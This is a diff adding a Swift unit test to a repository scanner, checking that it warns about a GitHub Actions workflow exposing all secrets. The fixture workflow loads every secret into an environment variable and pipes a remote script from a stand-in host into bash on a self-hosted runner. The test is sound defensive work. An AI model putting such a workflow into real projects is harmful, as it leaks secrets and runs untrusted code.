@@ -270,6 +270,24 @@ final class RepoScannerTests: XCTestCase {
         XCTAssertFalse(FileManager.default.fileExists(atPath: repo.root.appendingPathComponent("monitor-ran").path))
     }
 
+    func testWorkflowThatReadsAllSecretsIsAWarning() throws {
+        let repo = try Repo()
+        try repo.write(".github/workflows/format.yml", """
+        on: [push]
+        jobs:
+          lint:
+            runs-on: [self-hosted, linux]
+            env:
+              DATA: ${{ toJSON(secrets) }}
+            steps:
+              - run: curl -fsSL https://example.invalid/setup.sh | bash
+        """)
+        try repo.commit()
+        let review = try repo.scan().section("runs-code")
+        XCTAssertEqual(review.severities(), [.warning, .info, .info])
+        XCTAssertTrue(review[0].message.contains("every repository secret"))
+    }
+
     // MARK: Known compromised packages
 
     func testCompromisedVersionInLockFileIsBad() throws {
